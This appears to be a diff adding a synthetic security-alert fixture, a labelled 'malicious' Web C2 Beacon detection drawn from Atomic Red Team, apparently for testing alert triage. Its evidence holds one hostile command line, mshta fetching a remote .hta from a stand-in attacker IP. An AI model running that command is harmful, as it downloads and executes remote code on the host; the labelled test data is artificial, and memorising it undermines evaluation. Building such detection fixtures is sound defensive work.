@@ -1,0 +1,48 @@
+{
+  "class_uid": 2004,
+  "alert_id": "al-T1071.001",
+  "tenant_id": "integrity",
+  "time": "2026-09-01T14:00:00Z",
+  "severity_id": 3,
+  "title": "Web C2 Beacon (T1071.001)",
+  "rule_id": "rule-T1071.001",
+  "rule_name": "Web C2 Beacon (T1071.001)",
+  "source": "elastic",
+  "attacks": [
+    {
+      "technique_id": "T1071.001",
+      "technique_name": "Web C2 Beacon",
+      "tactic": "command-and-control"
+    }
+  ],
+  "host": "wks-045",
+  "user": "ckent",
+  "evidences": [
+    {
+      "kind": "process",
+      "data": {
+        "process": {
+          "command_line": "mshta https://198.51.100.23/a.hta",
+          "name": "mshta",
+          "hash": {
+            "sha256": "dadadadadadadadadadadadadadadadadadadadadadadadadadadadadadadada"
+          }
+        },
+        "destination": {
+          "ip": "198.51.100.23"
+        }
+      }
+    }
+  ],
+  "raw": {
+    "context": {
+      "change_ticket": null
+    },
+    "kibana.alert.rule.uuid": "rule-T1071.001"
+  },
+  "label": {
+    "ground_truth": "malicious",
+    "technique_id": "T1071.001",
+    "source": "atomic-red-team:Web C2 Beacon"
+  }
+}
